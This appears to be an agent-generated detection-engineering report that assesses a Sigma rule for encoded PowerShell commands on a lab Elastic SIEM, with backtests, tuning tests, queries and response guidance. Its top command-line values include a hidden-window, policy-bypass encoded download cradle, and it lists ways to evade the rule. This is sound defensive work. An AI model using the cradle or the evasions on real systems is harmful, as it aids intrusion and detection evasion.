@@ -1,0 +1,439 @@
+{
+  "draft_version": "0.1.0",
+  "rule_title": "PowerShell Launched With an Encoded Command",
+  "rule_id": "0d4e7c12-8a5b-4f3e-b2d1-9c6a3e8f7b02",
+  "rule_path": "rules/windows/process_creation/powershell_encoded_command.yml",
+  "level": "medium",
+  "tags": [
+    "attack.execution",
+    "attack.t1059.001",
+    "attack.defense-evasion",
+    "attack.t1027"
+  ],
+  "model": "your coding agent (via draft mcp)",
+  "generated_at": "2026-11-26T23:12:25+00:00",
+  "targets": [
+    {
+      "name": "soc-lab-elastic",
+      "role": "siem",
+      "platform": "elastic",
+      "capability_tier": 1,
+      "executed_by": "agent",
+      "status": "assessed",
+      "error": null,
+      "translation": {
+        "backend": "pySigma-backend-elasticsearch (ESQLBackend)",
+        "pipelines": [
+          "ecs_windows (pySigma-backend-elasticsearch)"
+        ],
+        "supported": true,
+        "unsupported_reason": null,
+        "source": "soclab-sysmon",
+        "baseline_condition": "(ends_with(process.executable.caseless, \"\\\\powershell.exe\") or ends_with(process.executable.caseless, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")",
+        "condition": "(ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")",
+        "mappings": [
+          {
+            "source": "process.executable.caseless",
+            "target": "process.executable",
+            "origin": "translator",
+            "reason": "The candidate is populated on 100.0% of events and 100.0% of hosts, and contains the process executable path represented by the missing caseless sub-field.",
+            "side_effect": "loses case-insensitivity; matching on the base field is case-sensitive in ES|QL"
+          }
+        ],
+        "absent_fields": [
+          "process.pe.original_file_name"
+        ],
+        "translator_notes": "Approved-for-review mapping applied for this run: process.executable.caseless -> process.executable, with loss of case-insensitivity. No equivalent field was found for process.pe.original_file_name; it remains unresolved and needs telemetry/schema attention."
+      },
+      "window_days": 7,
+      "window_note": null,
+      "fleet_hosts": 50,
+      "logsource_hosts": 50,
+      "logsource_hosts_pct": 100.0,
+      "field_coverage": [
+        {
+          "field": "process.executable",
+          "events_pct": 100.0,
+          "hosts_pct": 100.0,
+          "evidence": 6
+        },
+        {
+          "field": "process.pe.original_file_name",
+          "events_pct": 0.0,
+          "hosts_pct": 0.0,
+          "evidence": 6
+        },
+        {
+          "field": "process.command_line",
+          "events_pct": 100.0,
+          "hosts_pct": 100.0,
+          "evidence": 6
+        }
+      ],
+      "hits": 217,
+      "hits_per_1k_hosts_per_day": 620.0,
+      "distinct_hosts": 44,
+      "distinct_users": 3,
+      "tuning_fields": [
+        {
+          "field": "host.name",
+          "top": [
+            {
+              "value": "WKS-2210",
+              "hits": 6,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6007",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6042",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6021",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6028",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6035",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6014",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6049",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6056",
+              "hits": 5,
+              "hosts": 1
+            },
+            {
+              "value": "WKS-6000",
+              "hits": 5,
+              "hosts": 1
+            }
+          ],
+          "top1_share": 0.028,
+          "top3_share": 0.074,
+          "evidence": 9
+        },
+        {
+          "field": "user.name",
+          "top": [
+            {
+              "value": "SYSTEM",
+              "hits": 215,
+              "hosts": 43
+            },
+            {
+              "value": "mkline",
+              "hits": 1,
+              "hosts": 1
+            },
+            {
+              "value": "jparker",
+              "hits": 1,
+              "hosts": 1
+            }
+          ],
+          "top1_share": 0.991,
+          "top3_share": 1.0,
+          "evidence": 10
+        },
+        {
+          "field": "process.command_line",
+          "top": [
+            {
+              "value": "powershell.exe -NonInteractive -enc JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnADsAJABzAHIAYwA9ACcAaAB0AHQAcAA6AC8ALwBzAGMAYwBtAC0AMAAxAC4AYwBvAHIAcAAuAGwAYQBiAC8AcwBjAHIAaQBwAHQAcwAvAGkAbgB2AGUAbgB0AG8AcgB5AC4AcABzADEAJwA7ACQAYgBvAGQAeQA9AEkAbgB2AG8AawBlAC0AUgBlAHMA",
+              "hits": 216,
+              "hosts": 43
+            },
+            {
+              "value": "powershell.exe -nop -w hidden -ep bypass -enc JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAHcALgBIAGUAYQBkAGUAcgBzAC4AQQBkAGQAKAAnAFUAcwBlAHIALQBBAGcAZQBuAH",
+              "hits": 1,
+              "hosts": 1
+            }
+          ],
+          "top1_share": 0.995,
+          "top3_share": 1.0,
+          "evidence": 11
+        },
+        {
+          "field": "process.parent.executable",
+          "top": [
+            {
+              "value": "C:\\Windows\\System32\\svchost.exe",
+              "hits": 215,
+              "hosts": 43
+            },
+            {
+              "value": "C:\\Windows\\System32\\wscript.exe",
+              "hits": 1,
+              "hosts": 1
+            },
+            {
+              "value": "C:\\Windows\\System32\\cmd.exe",
+              "hits": 1,
+              "hosts": 1
+            }
+          ],
+          "top1_share": 0.991,
+          "top3_share": 1.0,
+          "evidence": 12
+        }
+      ],
+      "tuning_tests": [
+        {
+          "field": "user.name",
+          "excluded_values": [
+            "SYSTEM"
+          ],
+          "hits_before": 217,
+          "hits_after": 2,
+          "reduction_pct": 99.1,
+          "rationale": "SYSTEM accounts for the dominant user.name value among rule hits and is plausibly associated with scheduled or service-driven inventory activity; validate before excluding.",
+          "robustness_tradeoff": "An attacker executing through a SYSTEM service or scheduled task would be hidden by this exclusion.",
+          "evidence": 13
+        },
+        {
+          "field": "process.parent.executable",
+          "excluded_values": [
+            "C:\\Windows\\System32\\svchost.exe"
+          ],
+          "hits_before": 217,
+          "hits_after": 2,
+          "reduction_pct": 99.1,
+          "rationale": "svchost.exe is the dominant parent process among rule hits and is plausibly associated with service-hosted inventory or management activity; validate before excluding.",
+          "robustness_tradeoff": "An attacker using a service-hosted or otherwise svchost-launched PowerShell process would be hidden by this exclusion.",
+          "evidence": 14
+        }
+      ],
+      "scores": {
+        "coverage": "medium",
+        "coverage_reasons": [
+          "alternative field `process.pe.original_file_name` populated on 0.0% of events; that branch of the rule is mostly blind"
+        ],
+        "precision": "low",
+        "precision_reasons": [
+          "620.0 hits / 1k hosts / day",
+          "top value of `user.name` holds 99% of hits",
+          "top value of `process.command_line` holds 100% of hits",
+          "top value of `process.parent.executable` holds 99% of hits"
+        ],
+        "dominated_by": [
+          "user.name",
+          "process.command_line",
+          "process.parent.executable"
+        ],
+        "verdict": "TUNE FIRST",
+        "verdict_reasons": [
+          "precision is low",
+          "coverage is medium",
+          "a few values dominate `user.name`, `process.command_line`, `process.parent.executable`, so tuning should help"
+        ]
+      },
+      "robustness": {
+        "level": 3,
+        "rationale": "The translated rule keys on PowerShell or pwsh executable identity plus encoded-command argument markers. That is characteristic of abuse of a pre-existing tool, but the Elastic translation uses case-sensitive process.executable after mapping from the missing caseless sub-field and case-sensitive LIKE matching for the command line; the weakest clause is therefore easy to evade without changing the objective. Telemetry is Sysmon process-creation data, which is stronger than application-level logging, but the missing OriginalFileName field removes a useful rename-resistant observable.",
+        "evasions": [
+          "Change the executable casing so the case-sensitive process.executable match does not fire.",
+          "Use an alternate PowerShell invocation or launcher that does not end in powershell.exe or pwsh.exe.",
+          "Change the encoded-command switch spelling, casing, spacing, or argument layout so the literal LIKE patterns do not match.",
+          "Use an alternate execution method or encode/decode the payload without the matched command-line markers."
+        ]
+      },
+      "analyst_notes": "The source covered 100.0% of the 50-host Windows fleet and 100.0% of 782 Sysmon process-creation events for the measured window; process.command_line was populated on 100.0% of events and hosts, while process.pe.original_file_name was populated on 0.0% of events and hosts. The 7-day backtest returned 217 hits across 44 hosts and 3 users, or 620.0 hits per 1,000 hosts per day. SYSTEM accounted for 215 hits across 43 hosts and excluding it reduced the measured load to 2 hits across 2 hosts; C:\\Windows\\System32\\svchost.exe was the parent for 215 hits across 43 hosts and excluding it likewise reduced the measured load to 2 hits across 2 hosts. Tune and validate these concentrations before deployment; do not apply either exclusion blindly.",
+      "query_log": [
+        {
+          "id": 1,
+          "purpose": "schema discovery (DRAFT keeps field names only and discards the row)",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | LIMIT 1",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 2,
+          "purpose": "fleet host count (windows hosts)",
+          "query": "FROM soclab-sysmon,soclab-winsecurity,soclab-powershell,soclab-dns,soclab-firewall,soclab-linuxauth | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | WHERE host.os.family == \"windows\" | STATS fleet_hosts = COUNT_DISTINCT(`host.name`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 3,
+          "purpose": "log source + field coverage",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.executable.caseless` = TO_STRING(NULL), `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | STATS events = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), f0_events = COUNT(`process.executable.caseless`), f0_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.executable.caseless` IS NOT NULL, f1_events = COUNT(`process.pe.original_file_name`), f1_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.pe.original_file_name` IS NOT NULL, f2_events = COUNT(`process.command_line`), f2_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.command_line` IS NOT NULL | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 4,
+          "purpose": "candidate field population",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | STATS events = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), f0_events = COUNT(`process.executable`), f0_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.executable` IS NOT NULL, f1_events = COUNT(`process.parent.executable`), f1_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.parent.executable` IS NOT NULL | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 5,
+          "purpose": "fleet host count (windows hosts)",
+          "query": "FROM soclab-sysmon,soclab-winsecurity,soclab-powershell,soclab-dns,soclab-firewall,soclab-linuxauth | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | WHERE host.os.family == \"windows\" | STATS fleet_hosts = COUNT_DISTINCT(`host.name`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 6,
+          "purpose": "log source + field coverage",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | STATS events = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), f0_events = COUNT(`process.executable`), f0_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.executable` IS NOT NULL, f1_events = COUNT(`process.pe.original_file_name`), f1_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.pe.original_file_name` IS NOT NULL, f2_events = COUNT(`process.command_line`), f2_hosts = COUNT_DISTINCT(`host.name`) WHERE `process.command_line` IS NOT NULL | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 7,
+          "purpose": "backtest (probe window)",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 1 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), users = COUNT_DISTINCT(`user.name`), first_seen = MIN(`@timestamp`), last_seen = MAX(`@timestamp`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": 0.1,
+          "error": null
+        },
+        {
+          "id": 8,
+          "purpose": "backtest (full window)",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), users = COUNT_DISTINCT(`user.name`), first_seen = MIN(`@timestamp`), last_seen = MAX(`@timestamp`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": 0.1,
+          "error": null
+        },
+        {
+          "id": 9,
+          "purpose": "top values of host.name",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`) BY value = `host.name` | SORT hits DESC | LIMIT 10",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 10,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 10,
+          "purpose": "top values of user.name",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`) BY value = `user.name` | SORT hits DESC | LIMIT 10",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 3,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 11,
+          "purpose": "top values of process.command_line",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`) BY value = `process.command_line` | SORT hits DESC | LIMIT 10",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 2,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 12,
+          "purpose": "top values of process.parent.executable",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE ((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`) BY value = `process.parent.executable` | SORT hits DESC | LIMIT 10",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 3,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 13,
+          "purpose": "tuning test on user.name",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE (((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) AND (`user.name` IS NULL OR `user.name` NOT IN (\"SYSTEM\"))) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), users = COUNT_DISTINCT(`user.name`), first_seen = MIN(`@timestamp`), last_seen = MAX(`@timestamp`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        },
+        {
+          "id": 14,
+          "purpose": "tuning test on process.parent.executable",
+          "query": "FROM soclab-sysmon | WHERE `@timestamp` >= TO_DATETIME(\"2026-07-28T00:00:00Z\") - 7 days AND `@timestamp` < TO_DATETIME(\"2026-07-28T00:00:00Z\") | EVAL `process.pe.original_file_name` = TO_STRING(NULL) | WHERE event.code == \"1\" AND event.provider == \"Microsoft-Windows-Sysmon\" | WHERE (((ends_with(process.executable, \"\\\\powershell.exe\") or ends_with(process.executable, \"\\\\pwsh.exe\") or process.pe.original_file_name in (\"PowerShell.EXE\", \"pwsh.dll\")) and (process.command_line like \"* -enc *\" or process.command_line like \"* -encodedcommand *\" or process.command_line like \"* -ec *\" or process.command_line like \"* -e *\")) AND (`process.parent.executable` IS NULL OR `process.parent.executable` NOT IN (\"C:\\\\Windows\\\\System32\\\\svchost.exe\"))) | STATS hits = COUNT(*), hosts = COUNT_DISTINCT(`host.name`), users = COUNT_DISTINCT(`user.name`), first_seen = MIN(`@timestamp`), last_seen = MAX(`@timestamp`) | LIMIT 1000",
+          "status": "done",
+          "executed_by": "agent",
+          "rows": 1,
+          "elapsed_s": null,
+          "error": null
+        }
+      ]
+    }
+  ],
+  "deployment": {
+    "recommended": [
+      "soc-lab-elastic"
+    ],
+    "reason": "soc-lab-elastic scores TUNE FIRST with 100.0% host coverage"
+  },
+  "ads": {
+    "goal": "Detect PowerShell or pwsh process creation using encoded-command switches, a common way to conceal PowerShell payloads.",
+    "categorization": "Execution — Command and Scripting Interpreter: PowerShell (MITRE ATT&CK T1059.001).",
+    "strategy_abstract": "The detection requires a PowerShell-family executable identity and a process command line containing one of the encoded-command switch markers.",
+    "technical_context": "The rule runs on soclab-sysmon Sysmon process-creation events. The measured source covered 100.0% of the 50-host Windows fleet and 100.0% of 782 events; process.command_line was populated on 100.0% of events and hosts. The caseless executable field was unavailable and was mapped to process.executable, while process.pe.original_file_name was unavailable at 0.0% population.",
+    "blind_spots": [
+      "The missing process.pe.original_file_name field removes rename-resistant matching.",
+      "The mapped process.executable field is case-sensitive in this Elastic translation, so casing changes can evade it.",
+      "Elastic LIKE matching on process.command_line is case-sensitive and only covers the listed literal switch patterns.",
+      "The rule's 7-day load was 217 hits across 44 hosts and 3 users, dominated by SYSTEM and svchost.exe activity; exclusions would create attacker hiding places."
+    ],
+    "false_positives": [
+      "SYSTEM-driven activity: 215 of 217 hits across 43 hosts.",
+      "PowerShell launched by C:\\Windows\\System32\\svchost.exe: 215 of 217 hits across 43 hosts.",
+      "The remaining measured hits included users mkline and jparker, and parents wscript.exe and cmd.exe; validate these before tuning."
+    ],
+    "validation": "Run a controlled PowerShell encoded-command test that creates a benign observable process, then repeat with alternate casing and switch forms to verify both expected detection and known blind spots.",
+    "priority": "High-impact behavior, but TUNE FIRST because the measured load was 620.0 hits per 1,000 hosts per day and 99.1% of hits were attributable to the dominant SYSTEM and svchost.exe concentrations.",
+    "response": [
+      "Confirm the process executable, parent process, user, host, and full command line.",
+      "Decode the Base64 payload in a controlled analysis environment and identify contacted URLs, files, and follow-on actions.",
+      "Determine whether the SYSTEM or svchost.exe context is an approved inventory or management workflow.",
+      "Check for persistence, service creation, scheduled tasks, network connections, and related child processes.",
+      "Contain the host and escalate for incident response when the encoded payload or launch context is unauthorized."
+    ]
+  },
+  "summary": "This rule needs tuning and a telemetry improvement: validate the SYSTEM and svchost.exe concentrations, and restore a populated OriginalFileName-equivalent field or accept the resulting blind spot and case-sensitive executable matching. In this environment DRAFT places it as TUNE FIRST for soc-lab-elastic, not ready for immediate broad deployment until those issues are reviewed."
+}
